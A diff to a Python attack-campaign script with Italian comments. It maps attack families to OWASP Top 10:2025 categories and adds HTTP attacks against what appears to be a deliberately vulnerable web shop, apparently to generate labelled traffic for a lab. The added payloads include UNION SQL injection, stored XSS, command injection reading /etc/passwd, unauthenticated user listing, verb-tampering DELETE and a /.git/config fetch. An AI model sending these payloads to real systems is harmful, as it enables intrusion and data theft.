@@ -38,9 +38,12 @@ CSV_COLUMNS = (
     "bersaglio",
 )
 
-# Categorie OWASP Top 10:2025 verificate (T3.4): SQL injection e XSS riflesso
-# confluiscono in A05 Injection nel 2025; IDOR e path traversal sono A01 Broken
-# Access Control; ffuf/nikto su percorsi nascosti sono A02 Security Misconfiguration.
+# Categorie OWASP Top 10:2025 verificate (T3.4): SQL injection (anche UNION),
+# command injection e XSS (riflesso e persistente) confluiscono in A05 Injection
+# nel 2025; IDOR, accesso senza token e verb tampering sono A01 Broken Access
+# Control; ffuf/nikto su percorsi nascosti e .git/config sono A02 Security
+# Misconfiguration; credenziali errate sono A07 Authentication Failures
+# (nome ufficiale 2025, accorciato rispetto al 2021 "Identification and ...").
 CATEGORY = {
     "sqlmap": f"A05:{OWASP_EDITION} Injection",
     "xss": f"A05:{OWASP_EDITION} Injection",
@@ -49,6 +52,13 @@ CATEGORY = {
     "path_traversal": f"A01:{OWASP_EDITION} Broken Access Control",
     "ffuf": f"A02:{OWASP_EDITION} Security Misconfiguration",
     "nikto": f"A02:{OWASP_EDITION} Security Misconfiguration",
+    # Nuove famiglie della campagna variegata (Fase 3): ogni chiave documenta
+    # il mapping fra famiglia di attacco e categoria OWASP Top 10:2025.
+    "sqli_union": f"A05:{OWASP_EDITION} Injection",
+    "command_injection": f"A05:{OWASP_EDITION} Injection",
+    "auth_failure": f"A07:{OWASP_EDITION} Authentication Failures",
+    "broken_access": f"A01:{OWASP_EDITION} Broken Access Control",
+    "info_disclosure": f"A02:{OWASP_EDITION} Security Misconfiguration",
 }
 
 
@@ -89,6 +99,44 @@ ATTACKS: tuple[Attack, ...] = (
     Attack(
         "sfruttamento", "requests", "xss-riflesso", "xss",
         "/rest/products/search?q=%3Cscript%3Ealert(%27xss%27)%3C%2Fscript%3E", "http",
+    ),
+    # Campagna variegata (Fase 3): ulteriori famiglie per coprire piu' categorie.
+    # UNION-based injection sul parametro di ricerca (A05 Injection).
+    Attack(
+        "sfruttamento", "requests", "sqli-union-search", "sqli_union",
+        "/rest/products/search?q=%27%20UNION%20SELECT%20null%2Cnull%2Cnull--", "http",
+    ),
+    # XSS persistente: il commento malevolo viene salvato e rieletto (A05).
+    Attack(
+        "sfruttamento", "requests", "xss-persistente", "xss",
+        "/api/Feedbacks", "http", "POST",
+        "{\"comment\":\"<script>alert('xss')</script>\",\"rating\":5}",
+    ),
+    # Accesso all'elenco utenti senza token (A01 Broken Access Control).
+    Attack(
+        "sfruttamento", "requests", "accesso-admin", "broken_access",
+        "/api/Users", "http",
+    ),
+    # Login con credenziali errate (A07 Authentication Failures).
+    Attack(
+        "sfruttamento", "requests", "auth-failure", "auth_failure",
+        "/rest/user/login", "http", "POST",
+        "{\"email\":\"nonexistent\",\"password\":\"wrongpass\"}",
+    ),
+    # Command injection parametrica nella ricerca (A05 Injection).
+    Attack(
+        "sfruttamento", "requests", "command-injection", "command_injection",
+        "/rest/products/search?q=%3B%20cat%20%2Fetc%2Fpasswd", "http",
+    ),
+    # Verb tampering: DELETE su un item del carrello (A01).
+    Attack(
+        "sfruttamento", "requests", "verb-tampering", "broken_access",
+        "/api/BasketItems/{id}", "http", "DELETE",
+    ),
+    # Divulgazione di configurazione sensibile (A02 Security Misconfiguration).
+    Attack(
+        "sfruttamento", "requests", "information-disclosure", "info_disclosure",
+        "/.git/config", "http",
     ),
 )
 
@@ -165,6 +213,9 @@ def _http(attack: Attack, url: str, ip: str, timeout: float) -> None:
         if attack.method == "POST":
             headers["Content-Type"] = "application/json"
             requests.post(url, data=attack.payload, headers=headers, timeout=timeout, allow_redirects=False)
+        elif attack.method == "DELETE":
+            # Verb tampering: serve il metodo reale, non un GET simulato.
+            requests.delete(url, headers=headers, timeout=timeout, allow_redirects=False)
         else:
             requests.get(url, headers=headers, timeout=timeout, allow_redirects=False)
     except requests.RequestException as exc:
